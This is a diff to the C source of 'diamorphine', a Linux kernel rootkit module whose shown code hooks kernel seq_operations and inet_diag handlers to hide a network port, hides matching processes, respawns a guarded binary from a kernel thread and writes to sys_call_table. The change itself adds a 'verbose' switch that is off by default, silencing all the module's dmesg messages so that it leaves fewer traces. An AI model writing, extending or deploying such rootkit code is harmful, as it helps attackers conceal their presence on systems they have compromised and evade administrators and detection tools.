@@ -641,6 +641,16 @@ module_param(kill_on_unload, bool, 0400);
 MODULE_PARM_DESC(kill_on_unload,
 	"Kill the guarded binary when the module is unloaded");
 
+static bool verbose;
+module_param(verbose, bool, 0400);
+MODULE_PARM_DESC(verbose,
+	"Print diagnostics to dmesg (default 0 = silent)");
+
+#define dia_info(fmt, ...) \
+	do { if (verbose) pr_info(fmt, ##__VA_ARGS__); } while (0)
+#define dia_err_ratelimited(fmt, ...) \
+	do { if (verbose) pr_err_ratelimited(fmt, ##__VA_ARGS__); } while (0)
+
 static struct task_struct *dia_guard_task;
 
 static bool
@@ -746,10 +756,10 @@ dia_guard_fn(void *data)
 			int ret = dia_spawn_target();
 
 			if (ret)
-				pr_err_ratelimited("diamorphine: spawn %s failed: %d\n",
+				dia_err_ratelimited("diamorphine: spawn %s failed: %d\n",
 						   target_path, ret);
 			else {
-				pr_info_ratelimited("diamorphine: spawned %s\n",
+				dia_info("diamorphine: spawned %s\n",
 						    target_path);
 				/* Close the exec -> scan visibility window. */
 				dia_hide_matching_tasks();
@@ -848,7 +858,7 @@ dia_hook_seq_ops(const char *symbol, struct seq_operations **slot,
 
 	ops = (struct seq_operations *)resolve_sym((char *)symbol);
 	if (!ops) {
-		pr_info("diamorphine: %s not found (CONFIG_KALLSYMS_ALL?)\n",
+		dia_info("diamorphine: %s not found (CONFIG_KALLSYMS_ALL?)\n",
 			symbol);
 		return;
 	}
@@ -861,7 +871,7 @@ dia_hook_seq_ops(const char *symbol, struct seq_operations **slot,
 	protect_memory();
 	*slot = ops;
 
-	pr_info("diamorphine: filtering port %d from %s\n", hide_port, symbol);
+	dia_info("diamorphine: filtering port %d from %s\n", hide_port, symbol);
 }
 
 /*
@@ -979,7 +989,7 @@ dia_hook_diag(const char *symbol, struct inet_diag_handler **slot,
 	*slot = handler;
 	*owner_slot = owner;
 
-	pr_info("diamorphine: hiding port %d from %s\n", hide_port, symbol);
+	dia_info("diamorphine: hiding port %d from %s\n", hide_port, symbol);
 	return true;
 }
 
@@ -1052,7 +1062,7 @@ dia_net_hide_init(void)
 	if (!hide_port)
 		return;
 	if (hide_port < 1 || hide_port > 65535) {
-		pr_info("diamorphine: invalid hide_port %d, disabled\n",
+		dia_info("diamorphine: invalid hide_port %d, disabled\n",
 			hide_port);
 		hide_port = 0;
 		return;
@@ -1107,7 +1117,7 @@ static void
 dia_net_hide_init(void)
 {
 	if (hide_port)
-		pr_info("diamorphine: hide_port ignored on this arch/config\n");
+		dia_info("diamorphine: hide_port ignored on this arch/config\n");
 }
 
 static void
@@ -1156,7 +1166,7 @@ diamorphine_init(void)
 	init_begin = (unsigned long)resolve_sym("__init_begin");
 #if defined(CONFIG_STRICT_KERNEL_RWX)
 	if (!(dia_update_mapping_prot && start_rodata && init_begin))
-		pr_info("diamorphine: using vmap alias for sys_call_table\n");
+		dia_info("diamorphine: using vmap alias for sys_call_table\n");
 #endif
 #elif defined(CONFIG_ARM)
 #if LINUX_VERSION_CODE < KERNEL_VERSION(5, 13, 0)
@@ -1233,7 +1243,7 @@ diamorphine_init(void)
 			guard_interval_ms = 100;
 		dia_guard_task = kthread_run(dia_guard_fn, NULL, "dia_guard");
 		if (IS_ERR(dia_guard_task)) {
-			pr_info("diamorphine: guard thread failed: %ld\n",
+			dia_info("diamorphine: guard thread failed: %ld\n",
 				PTR_ERR(dia_guard_task));
 			dia_guard_task = NULL;
 		}
